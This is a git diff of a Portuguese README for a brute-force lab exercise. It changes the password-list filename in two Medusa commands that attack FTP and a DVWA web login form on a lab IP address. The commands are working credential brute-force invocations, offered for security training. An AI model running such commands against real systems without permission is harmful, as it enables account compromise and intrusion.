@@ -10,12 +10,12 @@ Simulação de ataques de força bruta em FTP, formulário web (DVWA) e SMB (pas
 ## Cenário 1 — Força bruta em FTP
 
 ```bash
-medusa -h 192.168.56.103 -U users.txt -P passwords.txt -M ftp -t 6
+medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
 ```
 ## Cenário 2 — Formulário web (DVWA)
 
 ```bash
-medusa -h 192.168.56.103 -U users.txt -P passwords.txt -M http \
+medusa -h 192.168.56.103 -U users.txt -P pass.txt -M http \
   -m DIR:/dvwa/vulnerabilities/brute/ \
   -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
   -m DENY_SIGNAL:"Username and/or password incorrect" \
